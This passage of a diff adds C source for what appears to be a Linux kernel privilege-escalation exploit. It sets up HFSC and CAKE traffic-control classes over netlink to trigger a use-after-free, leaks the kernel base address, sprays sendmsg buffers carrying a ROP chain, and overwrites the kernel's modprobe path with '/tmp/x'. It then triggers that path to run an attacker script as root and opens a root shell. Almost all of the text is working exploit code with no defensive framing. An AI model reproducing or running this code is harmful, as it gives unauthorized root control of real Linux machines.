+    int inet_sock_fd = socket(PF_INET, SOCK_DGRAM, 0);
+
+    if (inet_sock_fd == -1)
+        err_exit("[-] inet socket");
+
+    setsockopt(inet_sock_fd, SOL_SOCKET, SO_PRIORITY, &priority, sizeof(priority));
+
+    if (connect(inet_sock_fd, &iaddr, sizeof(iaddr)) == -1)
+        err_exit("[-] connect");
+
+    if (write(inet_sock_fd, data, size) == -1)
+        err_exit("[-] inet write");
+
+    close(inet_sock_fd);
+}
+
+bool check_modprobe(){
+    int fd;
+    char modprobe_path[100];
+
+    fd = open("/proc/sys/kernel/modprobe", O_RDONLY);
+    if (fd < 0)
+        return false;
+
+    read(fd, modprobe_path, 6);
+
+    close(fd);
+
+    modprobe_path[6] = '\0';
+
+    if(strcmp(modprobe_path, "/tmp/x"))
+        return false;
+
+    return true;
+}
+
+void trig_modprobe(){
+    char modprobe_path[20] = "/tmp/x\0";
+
+    int fd = open(modprobe_path, O_CREAT | O_RDWR, S_IRWXU | S_IRWXG | S_IRWXO);
+    if (fd < 0)
+        return;
+
+    write(fd, new_modprobe_content, sizeof(new_modprobe_content));
+    close(fd);
+
+    // Write file starting with ffff (does not match and type of file)
+    // OS will execute script at modprobe_path to try to identify file type
+    write_file("/tmp/z", "\xff\xff\xff\xff\0");
+    system("chmod 700 /tmp/z");
+
+    // Trigger modprobe_path
+    system("/tmp/z 2>/dev/null");
+
+    // Get root shell
+    system("/tmp/get_root");
+}
+
+uint64_t find_max(uint64_t arr[], int size) {
+    uint64_t max = arr[0];
+    for (int i = 1; i < size; i++) {
+        if (arr[i] > max) {
+            max = arr[i];
+        }
+    }
+    return max;
+}
+
+uint64_t find_min(uint64_t arr[], int size) {
+    uint64_t min = arr[0];
+    for (int i = 1; i < size; i++) {
+        if (arr[i] < min) {
+            min = arr[i];
+        }
+    }
+    return min;
+}
+
+int main(int argc, char **argv) {
+    if (check_modprobe()){
+        setuid(0);
+        setgid(0);
+        system("sh");
+        return 0;
+    }
+
+    if(fork()){
+        int status;
+
+        system("cp exploit /tmp/get_root");
+
+        while(!check_modprobe())
+            sleep(1);
+
+        printf("[*] Modprobe changed.\n");
+
+        trig_modprobe();
+
+        return 0;
+    }
+
+    save_state();
+
+    new_ns();
+
+    set_affinity(0);
+
+#define KASLR 20
+    uint64_t bases[KASLR] = {0,};
+
+    for(int i = 0 ; i < KASLR; i++){
+        leak_kaslr();
+        bases[i] = kbase;
+    }
+
+    kbase = find_min(bases, KASLR);
+
+    printf("[*] kbase: 0x%lx\n", kbase);
+
+    ip_link_lo_up();
+
+    char *buf = malloc(0x8000);
+    memset(buf, 0, 0x8000);
+
+    sockfd = socket(PF_NETLINK, SOCK_RAW, 0);
+    assert(sockfd != -1);
+
+    add_qdisc_hfsc(sockfd, TC_H_ROOT, 0x10000);
+    add_class_hfsc(sockfd, 0x10000, 0x10001, 8, 1, 0);
+    add_class_hfsc(sockfd, 0x10000, 0x10002, 8, 1, 0);
+
+    add_qdisc_cake(sockfd, 0x10001, 0x50000);
+
+    loopback_send(0x10001, 1000);
+
+    del_class(sockfd, 0x10001);
+
+    rop_chain((uint64_t*) buf);
+
+    usleep(300*1000);
+
+    spray_sendmsg(buf, 17000);
+
+    loopback_send(0x10002, 1);
+}
+```
